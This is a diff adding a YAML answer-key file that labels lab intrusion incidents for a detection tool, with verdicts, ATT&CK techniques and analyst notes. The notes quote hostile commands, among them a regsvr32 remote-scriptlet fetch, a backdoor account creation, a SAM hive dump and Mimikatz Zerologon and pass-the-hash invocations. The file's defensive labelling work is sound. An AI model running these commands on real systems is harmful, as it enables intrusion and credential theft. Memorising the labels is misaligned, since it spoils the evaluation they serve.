@@ -1,0 +1,1621 @@
+# Ground truth for triage-guard incidents. Written by a human via `tg label review`.
+# fingerprint = hash of the incident's event_uids; a mismatch means the label is stale.
+incidents:
+  SDWIN-190301125905/mordordc/1:
+    fingerprint: e5777fac16ae
+    verdict: malicious
+    techniques:
+    - T1222.001
+    key_events:
+    - SDWIN-190301125905:2843
+    - SDWIN-190301125905:2844
+    severity: critical
+    notes: 'DC: Add-DomainObjectAcl granted DCSync extended rights on the domain root (rule: Powerview Add-DomainObjectAcl
+      DCSync AD Extend Right), driven from ws5.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190301125905/workstation5/1:
+    fingerprint: a27da4cbb78f
+    verdict: malicious
+    techniques:
+    - T1059.001
+    - T1087.002
+    key_events:
+    - SDWIN-190301125905:2412
+    - SDWIN-190301125905:2459
+    severity: high
+    notes: PowerView loaded in PowerShell on ws5 (Invoke-ACLScanner, Invoke-UserHunter aliases); LDAP/DRS traffic
+      to DC. Precursor to the ACL change seen on the DC.
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190301174830/mordordc/1:
+    fingerprint: eddae964116f
+    verdict: malicious
+    techniques:
+    - T1003.006
+    key_events:
+    - SDWIN-190301174830:5126
+    - SDWIN-190301174830:5127
+    severity: critical
+    notes: 'DC: directory replication requested by a non-machine account (DS-Replication-Get-Changes GUID), with
+      inbound DRSGetNCChanges from ws5: DCSync.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190301174830/workstation5/1:
+    fingerprint: 2ca0671c03c8
+    verdict: malicious
+    techniques:
+    - T1003.006
+    - T1033
+    key_events:
+    - SDWIN-190301174830:558
+    severity: critical
+    notes: 'ws5: whoami /user from PowerShell, and on the wire DRSGetNCChanges to the DC = DCSync from a workstation.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190319020147/workstation5/1:
+    fingerprint: 3f47c6bd72c3
+    verdict: malicious
+    techniques:
+    - T1069.001
+    key_events:
+    - SDWIN-190319020147:83
+    - SDWIN-190319020147:113
+    severity: medium
+    notes: 'ws5: PowerShell runs net localgroup Administrators: local admin group discovery by the implant.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190319020729/workstation5/1:
+    fingerprint: 9fbdbf1a556f
+    verdict: malicious
+    techniques:
+    - T1087.001
+    key_events:
+    - SDWIN-190319020729:144
+    - SDWIN-190319020729:184
+    severity: medium
+    notes: 'ws5: PowerShell runs net user: local account discovery.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190319021158/mordordc/1:
+    fingerprint: ab792c0c7fad
+    verdict: unsure
+    techniques: []
+    key_events:
+    - SDWIN-190319021158:182
+    severity: low
+    notes: 'DC: only SAM password-policy enumeration (4661 by lsass on the domain object). Normal DCs do this too;
+      no source host visible, so it can''t be attributed.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190319023812/mordordc/1:
+    fingerprint: bb10a9440c52
+    verdict: benign
+    techniques: []
+    key_events:
+    - SDWIN-190319023812:192
+    - SDWIN-190319023812:215
+    severity: informational
+    notes: 'DC: WmiPrvSE-hosted PowerShell housekeeping (Get-Module, ConvertFrom-StringData, PSScriptPolicyTest
+      files). Same pattern on the DC in many unrelated datasets: environment noise.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190319023812/workstation5/1:
+    fingerprint: 7a5e0042b536
+    verdict: malicious
+    techniques:
+    - T1547.001
+    - T1059.001
+    - T1562.001
+    key_events:
+    - SDWIN-190319023812:29591
+    - SDWIN-190319023812:30361
+    - SDWIN-190319023812:17875
+    severity: high
+    notes: 'ws5: explorer.exe starts PowerShell that reads a payload from the HKCU ...CurrentVersion ''Debug'' value
+      and runs hidden -enc PowerShell: Run-key persistence firing at logon; AMSI bypass in script block.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190319024742/workstation5/1:
+    fingerprint: f6ba76f1c741
+    verdict: malicious
+    techniques:
+    - T1053.005
+    - T1059.001
+    key_events:
+    - SDWIN-190319024742:179
+    severity: high
+    notes: 'ws5: schtasks /Create daily task ''MordorSchtask'' that runs hidden PowerShell decoding a payload from
+      the registry.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190319131123/mordordc/1:
+    fingerprint: d8910ce16a16
+    verdict: benign
+    techniques: []
+    key_events:
+    - SDWIN-190319131123:8446
+    severity: informational
+    notes: 'DC: recurring WmiPrvSE PowerShell module housekeeping (Get-Module/Import-LocalizedData): environment
+      noise.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190319131123/workstation6/1:
+    fingerprint: e53de6be59c5
+    verdict: malicious
+    techniques:
+    - T1550.002
+    - T1003.001
+    key_events:
+    - SDWIN-190319131123:5409
+    - SDWIN-190319131123:5118
+    severity: critical
+    notes: 'ws6: logon flagged as overpass-the-hash plus PowerShell opening lsass.exe: credential theft and reuse.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190319145126/workstation6/1:
+    fingerprint: 23e629fb39f2
+    verdict: malicious
+    techniques:
+    - T1550.002
+    - T1550.003
+    key_events:
+    - SDWIN-190319145126:175
+    - SDWIN-190319145126:436
+    severity: critical
+    notes: 'ws6: Rubeus asktgt /user:pgustavo /rc4:<hash> /ptt asks for a TGT with an NTLM hash and injects it (overpass-the-hash,
+      pass-the-ticket); Kerberos AS to DC.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190403133337/mordordc/1:
+    fingerprint: 9b1faf00aad5
+    verdict: benign
+    techniques: []
+    key_events:
+    - SDWIN-190403133337:1966
+    severity: informational
+    notes: 'DC: recurring WmiPrvSE PowerShell module housekeeping: environment noise.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190403133337/workstation5/1:
+    fingerprint: c0c1d10296c1
+    verdict: malicious
+    techniques:
+    - T1574.001
+    - T1021.002
+    key_events:
+    - SDWIN-190403133337:417
+    - SDWIN-190403133337:5020
+    severity: high
+    notes: 'ws5: PowerShell drops wlbsctrl.dll (a DLL IKEEXT loads but that normally doesn''t exist) and stops IKEEXT
+      on \\WORKSTATION6 with sc: remote DLL hijack set-up.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190403133337/workstation6/1:
+    fingerprint: cd5b0c9a87b5
+    verdict: malicious
+    techniques:
+    - T1574.001
+    - T1021.002
+    key_events:
+    - SDWIN-190403133337:4534
+    - SDWIN-190403133337:4684
+    - SDWIN-190403133337:5617
+    severity: high
+    notes: 'ws6: wlbsctrl.dll written to System32 over the C$ admin share from ws5, then loaded by svchost (IKEEXT):
+      DLL hijack for code execution.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190518182022/workstation5/1:
+    fingerprint: ef73bba7a17f
+    verdict: malicious
+    techniques:
+    - T1059.005
+    - T1059.001
+    - T1562.001
+    - T1033
+    key_events:
+    - SDWIN-190518182022:259
+    - SDWIN-190518182022:918
+    severity: high
+    notes: 'ws5: wscript.exe launches Empire PowerShell (-noP -sta -w 1 -enc); AMSI bypass script block; whoami.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190518184306/mordordc/1:
+    fingerprint: 67663e91fc1f
+    verdict: benign
+    techniques: []
+    key_events:
+    - SDWIN-190518184306:1022
+    - SDWIN-190518184306:4940
+    severity: informational
+    notes: 'DC: SAM password-policy enumeration plus CollectGuestLogs (Azure guest agent) touching lsass/cmd. Same
+      mix appears on the DC in unrelated datasets: environment noise.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190518184306/workstation5/1:
+    fingerprint: fcdb1be04022
+    verdict: malicious
+    techniques:
+    - T1546.003
+    - T1059.001
+    key_events:
+    - SDWIN-190518184306:77304
+    - SDWIN-190518184306:5
+    severity: high
+    notes: 'ws5: WMI command-line event consumer persistence created; Empire PowerShell agent activity (beaconing
+      loop: Start-Sleep, Get-Random URIs).'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190518184306/workstation6/1:
+    fingerprint: ac4cf7b2d2e0
+    verdict: benign
+    techniques: []
+    key_events:
+    - SDWIN-190518184306:75733
+    - SDWIN-190518184306:76489
+    severity: informational
+    notes: 'ws6: CollectGuestLogs.exe (Azure VM guest agent) opens lsass and spawns cmd: known log-collection behaviour.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190518200432/workstation5/1:
+    fingerprint: 71d808da7c69
+    verdict: malicious
+    techniques:
+    - T1055
+    - T1562.001
+    key_events:
+    - SDWIN-190518200432:2435
+    - SDWIN-190518200432:1555
+    severity: critical
+    notes: 'ws5: remote threads created in notepad.exe, which then makes network connections: code injected into
+      notepad (Empire PSInject); AMSI bypass.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190518201207/mordordc/1:
+    fingerprint: d412ff353d4f
+    verdict: malicious
+    techniques:
+    - T1069.002
+    key_events:
+    - SDWIN-190518201207:716
+    severity: medium
+    notes: 'DC: Domain Admins group (RID 512) enumerated via SAMR, inbound from ws6: the DC side of the group discovery.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190518201207/workstation6/1:
+    fingerprint: aa94800b5d55
+    verdict: malicious
+    techniques:
+    - T1069.002
+    key_events:
+    - SDWIN-190518201207:510
+    severity: medium
+    notes: 'ws6: PowerShell runs net group "Domain Admins" /domain: domain admin group discovery; SAMR to DC.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190518202151/workstation5/1:
+    fingerprint: dbe070dbd3d3
+    verdict: malicious
+    techniques:
+    - T1003.001
+    key_events:
+    - SDWIN-190518202151:2460
+    - SDWIN-190518202151:2461
+    severity: critical
+    notes: 'ws5: powershell.exe opens a handle to lsass.exe and reads it (Mimikatz logonpasswords in memory).'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190518210125/workstation5/1:
+    fingerprint: 405e56d3f2d6
+    verdict: benign
+    techniques: []
+    key_events:
+    - SDWIN-190518210125:3305
+    - SDWIN-190518210125:5211
+    severity: informational
+    notes: 'ws5: only CollectGuestLogs.exe (Azure guest agent) touching lsass and starting cmd: benign.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190518210125/workstation6/1:
+    fingerprint: 06b01595e8c9
+    verdict: malicious
+    techniques:
+    - T1021.002
+    - T1569.002
+    - T1543.003
+    - T1059.001
+    key_events:
+    - SDWIN-190518210125:765
+    - SDWIN-190518210125:786
+    - SDWIN-190518210125:772
+    severity: high
+    notes: 'ws6: random-named service created over SMB/svcctl from ws5; services.exe -> cmd -> Empire PowerShell:
+      SMBExec lateral movement.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190518210652/workstation5/1:
+    fingerprint: 80d5b368a22c
+    verdict: malicious
+    techniques:
+    - T1021
+    - T1569.002
+    key_events:
+    - SDWIN-190518210652:1363
+    severity: high
+    notes: 'ws5: Invoke-PsExec cmdlet run; on the wire ws5 -> ws6 svcctl CreateService/StartService/DeleteService:
+      the source of the PsExec lateral movement.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190518210652/workstation6/1:
+    fingerprint: e6b137786796
+    verdict: malicious
+    techniques:
+    - T1021
+    - T1569.002
+    - T1543.003
+    - T1059.001
+    - T1562.001
+    - T1033
+    key_events:
+    - SDWIN-190518210652:1054
+    - SDWIN-190518210652:1213
+    - SDWIN-190518210652:1057
+    - SDWIN-190518210652:1827
+    severity: high
+    notes: 'ws6: service ''Updater'' created remotely via svcctl over RPC/TCP from ws5; runs Empire PowerShell launcher
+      as SYSTEM; AMSI bypass; whoami.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190518211052/workstation6/1:
+    fingerprint: d413cb0297ed
+    verdict: malicious
+    techniques:
+    - T1021.003
+    - T1059.001
+    - T1562.001
+    key_events:
+    - SDWIN-190518211052:30754
+    - SDWIN-190518211052:30816
+    - SDWIN-190518211052:18390
+    severity: high
+    notes: 'ws6: explorer.exe (DCOM ShellWindows) spawns cmd -> Empire PowerShell launcher; AMSI bypass.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190518211456/workstation5/1:
+    fingerprint: be3cdccb1574
+    verdict: malicious
+    techniques:
+    - T1021.006
+    key_events:
+    - SDWIN-190518211456:690
+    - SDWIN-190518211456:1416
+    severity: high
+    notes: 'ws5: PowerShell opens WinRM connections to start a remote PowerShell session: the source side of PSRemoting
+      lateral movement.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190518211456/workstation6/1:
+    fingerprint: 3aa739ec9727
+    verdict: malicious
+    techniques:
+    - T1021.006
+    - T1059.001
+    - T1562.001
+    key_events:
+    - SDWIN-190518211456:517
+    - SDWIN-190518211456:844
+    - SDWIN-190518211456:947
+    severity: high
+    notes: 'ws6: wsmprovhost.exe (WinRM) spawns Empire PowerShell launcher over remote PowerShell; AMSI bypass.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190518213907/workstation6/1:
+    fingerprint: 9d4630a9e625
+    verdict: malicious
+    techniques:
+    - T1047
+    - T1127.001
+    - T1021.002
+    - T1059.001
+    - T1562.001
+    key_events:
+    - SDWIN-190518213907:1092
+    - SDWIN-190518213907:1208
+    - SDWIN-190518213907:1864
+    severity: high
+    notes: 'ws6: pshell.xml written to Windows\Tasks over the admin share, WmiPrvSE -> cmd -> MSBuild pshell.xml
+      (inline C# compiled by csc) -> Empire PowerShell launcher; inbound WMI/DCOM from ws5; AMSI bypass.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190518221344/mordordc/1:
+    fingerprint: da9e1e601545
+    verdict: benign
+    techniques: []
+    key_events:
+    - SDWIN-190518221344:1592
+    - SDWIN-190518221344:2966
+    severity: informational
+    notes: 'DC (mordor.local): SAM password-policy enumeration and WmiPrvSE PowerShell housekeeping, the same pattern
+      as in many unrelated datasets: environment noise.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190518221344/workstation5/1:
+    fingerprint: ce3d47aa71ef
+    verdict: malicious
+    techniques:
+    - T1055.001
+    key_events:
+    - SDWIN-190518221344:497
+    - SDWIN-190518221344:593
+    severity: high
+    notes: 'ws5: powershell.exe creates a remote thread in notepad.exe, then notepad loads the PowerShell engine
+      and writes PSScriptPolicyTest files: DLL injection into notepad.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190518224039/mordordc/1:
+    fingerprint: f54300063fcf
+    verdict: unsure
+    techniques: []
+    key_events:
+    - SDWIN-190518224039:1375
+    severity: low
+    notes: 'DC: a single failed SCM database handle request; caller not visible.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190518224039/workstation5/1:
+    fingerprint: 9aa90a600fc2
+    verdict: malicious
+    techniques:
+    - T1069.001
+    - T1059.001
+    key_events:
+    - SDWIN-190518224039:244
+    - SDWIN-190518224039:855
+    severity: medium
+    notes: 'ws5: PowerView loaded; privileged SCM database opens = Find-LocalAdminAccess checking where the user
+      is local admin.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190518224039/workstation6/1:
+    fingerprint: da34a5f6c62e
+    verdict: unsure
+    techniques: []
+    key_events:
+    - SDWIN-190518224039:1072
+    severity: low
+    notes: 'ws6: a single failed SCM database handle request. Consistent with a remote admin-access check from ws5,
+      but nothing here identifies the caller.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190518230752/workstation5/1:
+    fingerprint: 2079e5d0ec48
+    verdict: malicious
+    techniques:
+    - T1558
+    - T1033
+    key_events:
+    - SDWIN-190518230752:5953
+    severity: critical
+    notes: 'ws5: PowerShell writes a .kirbi file for pgustavo@krbtgt (Mimikatz Kerberos ticket export); whoami /user.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190518235535/mordordc/1:
+    fingerprint: dae2a263fe27
+    verdict: malicious
+    techniques:
+    - T1003.004
+    key_events:
+    - SDWIN-190518235535:5280
+    - SDWIN-190518235535:5284
+    severity: critical
+    notes: 'DC: G$BCKUPKEY secrets (DPAPI domain backup keys) read via LSA, inbound from ws5.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190518235535/workstation5/1:
+    fingerprint: d17cffb5befc
+    verdict: malicious
+    techniques:
+    - T1003.004
+    key_events:
+    - SDWIN-190518235535:5186
+    - SDWIN-190518235535:5196
+    severity: critical
+    notes: 'ws5: PowerShell writes ntds_capi_*.pvk/.pfx (DPAPI domain backup keys); on the wire LsarRetrievePrivateData
+      to the DC: Mimikatz lsadump::backupkeys.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190519005224/mordordc/1:
+    fingerprint: 83eea36daac1
+    verdict: malicious
+    techniques:
+    - T1049
+    key_events: []
+    severity: low
+    notes: 'DC: the alerted events are WmiPrvSE PowerShell housekeeping (noise), but Zeek shows ws5 calling srvsvc
+      NetrSessionEnum on the DC: remote session discovery. Evidence is network-only.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190519005224/workstation5/1:
+    fingerprint: 1a1558f9dee5
+    verdict: malicious
+    techniques:
+    - T1049
+    - T1059.001
+    key_events:
+    - SDWIN-190519005224:3865
+    severity: medium
+    notes: 'ws5: PowerView loaded and srvsvc NetrSessionEnum sent to the DC: session enumeration (Get-NetSession).'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190625103712/workstation5/1:
+    fingerprint: 4d3d00b51a6b
+    verdict: malicious
+    techniques:
+    - T1003.002
+    key_events:
+    - SDWIN-190625103712:5627
+    - SDWIN-190625103712:5641
+    - SDWIN-190625103712:5655
+    severity: critical
+    notes: 'ws5: PowerShell reads the LSA JD/Skew1/GBG keys (SysKey parts) used to decrypt SAM hashes: Mimikatz
+      SAM dump.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-190625133822/workstation5/1:
+    fingerprint: 48e2b4fa2b6c
+    verdict: malicious
+    techniques:
+    - T1003.002
+    key_events:
+    - SDWIN-190625133822:227
+    severity: critical
+    notes: 'ws5: PowerShell runs reg save HKLM\sam: SAM hive dump for offline hash extraction.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-191027055035/workstation5/1:
+    fingerprint: 8cf8bdfcb18d
+    verdict: malicious
+    techniques:
+    - T1003.001
+    key_events:
+    - SDWIN-191027055035:4927
+    - SDWIN-191027055035:4928
+    severity: critical
+    notes: 'ws5: Task Manager opens lsass and writes lsass.DMP to the user''s Temp folder, in an interactive (RDP)
+      session: manual LSASS dump.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-191027223020/workstation5/1:
+    fingerprint: a6b006443de2
+    verdict: malicious
+    techniques:
+    - T1218.004
+    key_events:
+    - SDWIN-191027223020:577
+    - SDWIN-191027223020:626
+    severity: high
+    notes: 'ws5: Covenant GruntHTTP.exe runs InstallUtil /u on c:\ProgramData\GruntHTTP.dll with logging off: proxy
+      execution of the implant DLL.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-191225045202/it001/1:
+    fingerprint: d03e189750eb
+    verdict: malicious
+    techniques:
+    - T1112
+    - T1003
+    key_events:
+    - SDWIN-191225045202:505
+    - SDWIN-191225045202:506
+    - SDWIN-191225045202:421
+    severity: critical
+    notes: 'it001: PowerShell lowers LMCompatibilityLevel and changes NTLM restrictions, then accesses svchost processes:
+      Internal Monologue NetNTLMv1 downgrade to harvest hashes.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-200609225055/mordordc/1:
+    fingerprint: 878502235d29
+    verdict: benign
+    techniques: []
+    key_events:
+    - SDWIN-200609225055:270
+    - SDWIN-200609225055:5701
+    severity: informational
+    notes: 'DC: SAM password-policy enumeration plus CollectGuestLogs (Azure guest agent): environment noise.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-200609225055/workstation6/1:
+    fingerprint: d9e447a0c512
+    verdict: unsure
+    techniques: []
+    key_events:
+    - SDWIN-200609225055:5241
+    - SDWIN-200609225055:5242
+    severity: low
+    notes: 'ws6: svchost (CapabilityAccessManager) touches the microphone consent store. Some app used the microphone,
+      but the evidence doesn''t show which one.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-200721232741/workstation5/1:
+    fingerprint: 021670a173e1
+    verdict: malicious
+    techniques:
+    - T1218.010
+    - T1059.001
+    - T1562.001
+    key_events:
+    - SDWIN-200721232741:97
+    - SDWIN-200721232741:224
+    - SDWIN-200721232741:379
+    severity: high
+    notes: 'ws5: regsvr32 /s /n /u /i:http://10.10.10.5:8444/launcher.sct scrobj.dll (Squiblydoo) spawns the Empire
+      PowerShell launcher; AMSI bypass.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-200722001847/workstation5/1:
+    fingerprint: 035bc4b985bf
+    verdict: malicious
+    techniques:
+    - T1547.001
+    key_events:
+    - SDWIN-200722001847:289
+    severity: high
+    notes: 'ws5: PowerShell writes HKLM ...\CurrentVersion\Run\Updater with a PowerShell payload: Run-key persistence.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-200724174200/workstation6/1:
+    fingerprint: f23e8cf3edd0
+    verdict: malicious
+    techniques:
+    - T1546.003
+    - T1047
+    key_events:
+    - SDWIN-200724174200:1533
+    - SDWIN-200724174200:1533
+    severity: high
+    notes: 'ws6: WMI ActiveScriptEventConsumer created; scrcons.exe runs the script: WMI event subscription persistence
+      and execution.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-200805020926/mordordc/1:
+    fingerprint: 7fec48616b96
+    verdict: malicious
+    techniques:
+    - T1003.006
+    key_events:
+    - SDWIN-200805020926:120
+    - SDWIN-200805020926:122
+    severity: critical
+    notes: 'DC: directory replication by a non-machine account, inbound DRS from ws5: DCSync (Covenant).'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-200806015757/workstation6/1:
+    fingerprint: 8e741da4945f
+    verdict: malicious
+    techniques:
+    - T1570
+    - T1021.002
+    key_events:
+    - SDWIN-200806015757:62
+    severity: high
+    notes: 'ws6: GruntHTTP.exe written to ProgramData over the admin share: lateral tool transfer of the Covenant
+      implant.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-200806030120/mordordc/1:
+    fingerprint: f7bb121b153a
+    verdict: benign
+    techniques: []
+    key_events:
+    - SDWIN-200806030120:171
+    - SDWIN-200806030120:186
+    severity: informational
+    notes: 'DC: WmiPrvSE PowerShell housekeeping (PSScriptPolicyTest, module loads): environment noise.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-200806031938/mordordc/1:
+    fingerprint: 17a54e79c7ba
+    verdict: benign
+    techniques: []
+    key_events:
+    - SDWIN-200806031938:243
+    - SDWIN-200806031938:261
+    severity: informational
+    notes: 'DC: CollectGuestLogs.exe (Azure guest agent) touches lsass and starts cmd: benign.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-200806035621/workstation6/1:
+    fingerprint: db1d3d0726ab
+    verdict: malicious
+    techniques:
+    - T1047
+    - T1021
+    key_events:
+    - SDWIN-200806035621:845
+    - SDWIN-200806035621:996
+    severity: high
+    notes: 'ws6: WmiPrvSE starts C:\Windows\System32\GruntHTTP2.exe (Covenant implant), inbound WMI/DCOM from ws5:
+      remote WMI execution.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-200806115603/workstation5/1:
+    fingerprint: 213bffda3847
+    verdict: malicious
+    techniques:
+    - T1021.006
+    key_events:
+    - SDWIN-200806115603:1258
+    - SDWIN-200806115603:459
+    severity: high
+    notes: 'ws5: Covenant GruntHTTP.exe loads the PowerShell engine and opens WinRM connections: the source of the
+      remote PowerShell command.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-200806115603/workstation6/1:
+    fingerprint: 51321d53da3c
+    verdict: malicious
+    techniques:
+    - T1021.006
+    - T1003.001
+    key_events:
+    - SDWIN-200806115603:1520
+    - SDWIN-200806115603:1520
+    severity: critical
+    notes: 'ws6: wsmprovhost.exe (remote PowerShell session) opens lsass.exe: credential dumping over WinRM.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-200806130039/workstation5/1:
+    fingerprint: a13e59ef2a31
+    verdict: malicious
+    techniques:
+    - T1069.002
+    key_events:
+    - SDWIN-200806130039:77
+    severity: medium
+    notes: 'ws5: GruntHTTP.exe writes an ADSI schema cache file: LDAP queries from the implant (GetDomainGroup Domain
+      Admins).'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-200807103913/workstation5/1:
+    fingerprint: f2836ded1b6f
+    verdict: malicious
+    techniques:
+    - T1003.001
+    key_events:
+    - SDWIN-200807103913:3367
+    - SDWIN-200807103913:3368
+    severity: critical
+    notes: 'ws5: powershell.exe opens lsass and lsass touches the local SAM domain object: Mimikatz lsadump::lsa
+      /patch dumping hashes from LSASS.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-200904032946/workstation5/1:
+    fingerprint: ef09c106a544
+    verdict: malicious
+    techniques:
+    - T1548.002
+    - T1112
+    - T1059.001
+    key_events:
+    - SDWIN-200904032946:405
+    - SDWIN-200904032946:408
+    - SDWIN-200904032946:1186
+    severity: critical
+    notes: 'ws5: ms-settings\Shell\Open\command (DelegateExecute) hijacked, then fodhelper.exe spawns hidden PowerShell
+      reading a payload from HKCU: FodHelper UAC bypass to high integrity.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-200914080546/workstation5/1:
+    fingerprint: d5a15791e8d4
+    verdict: malicious
+    techniques:
+    - T1047
+    - T1136.001
+    key_events:
+    - SDWIN-200914080546:165
+    severity: high
+    notes: 'ws5: WMIC /node:WORKSTATION6 process call create "net user /add backdoor ...": remote WMI execution
+      to create a backdoor account.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-200914080546/workstation6/1:
+    fingerprint: 48ce543a9b8b
+    verdict: malicious
+    techniques:
+    - T1136.001
+    - T1047
+    key_events:
+    - SDWIN-200914080546:414
+    - SDWIN-200914080546:781
+    severity: high
+    notes: 'ws6: WmiPrvSE starts net user /add backdoor paw0rd1 and a local user is created: backdoor account via
+      remote WMI from ws5.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-200916232559/workstation5/1:
+    fingerprint: 8eb570484c8e
+    verdict: malicious
+    techniques:
+    - T1210
+    key_events:
+    - SDWIN-200916232559:90
+    - SDWIN-200916232559:138
+    severity: critical
+    notes: 'ws5: Covenant implant runs mimikatz lsadump::zerologon /exploit against MORDORDC$; NetrServerAuthenticate2/NetrServerPasswordSet2
+      on the wire: Zerologon (CVE-2020-1472) resets the DC machine password.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-200917174542/workstation6/1:
+    fingerprint: 74922197f908
+    verdict: malicious
+    techniques:
+    - T1021.003
+    key_events:
+    - SDWIN-200917174542:1674
+    - SDWIN-200917174542:3455
+    severity: high
+    notes: 'ws6: Excel started through DCOM (inbound IDispatch Invoke from ws5), writes Office add-in keys and makes
+      network connections: lateral movement via DCOM Excel (ExecuteExcel4Macro).'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-200918145959/mordordc/1:
+    fingerprint: 18c38112b507
+    verdict: benign
+    techniques: []
+    key_events:
+    - SDWIN-200918145959:313
+    severity: informational
+    notes: 'DC: WmiPrvSE PowerShell housekeeping: environment noise.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-200918145959/workstation6/1:
+    fingerprint: 576d2f874899
+    verdict: malicious
+    techniques:
+    - T1021.003
+    key_events:
+    - SDWIN-200918145959:3903
+    severity: high
+    notes: 'ws6: Excel makes a network connection after being instantiated via DCOM from ws5 (RegisterXLL lateral
+      movement).'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-200921001437/mordordc/1:
+    fingerprint: 667ab4a79e46
+    verdict: benign
+    techniques: []
+    key_events:
+    - SDWIN-200921001437:1782
+    severity: informational
+    notes: 'DC: WmiPrvSE PowerShell housekeeping: environment noise.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-200921001437/workstation6/1:
+    fingerprint: 2c327ccee37a
+    verdict: malicious
+    techniques:
+    - T1047
+    - T1059.001
+    - T1562.001
+    - T1033
+    key_events:
+    - SDWIN-200921001437:369
+    - SDWIN-200921001437:941
+    severity: high
+    notes: 'ws6: WmiPrvSE spawns the Empire PowerShell launcher (inbound IWbemServices from ws5); AMSI bypass; whoami.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-200921175806/mordordc/1:
+    fingerprint: 4af88390a680
+    verdict: benign
+    techniques: []
+    key_events:
+    - SDWIN-200921175806:13164
+    - SDWIN-200921175806:14374
+    severity: informational
+    notes: 'DC: SAM password-policy enumeration and WmiPrvSE PowerShell housekeeping: environment noise.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
+  SDWIN-200921175806/workstation5/1:
+    fingerprint: 4dcf133d37e4
+    verdict: malicious
+    techniques:
+    - T1053.005
+    - T1059.001
+    - T1562.001
+    key_events:
+    - SDWIN-200921175806:101
+    - SDWIN-200921175806:43274
+    severity: high
+    notes: 'ws5: schtasks /Create /RU system /SC ONLOGON ''MordorElevated'' running hidden PowerShell from a registry
+      payload; the task later fires under svchost.'
+    labeled_by: claude
+    labeled_on: '2026-12-14'
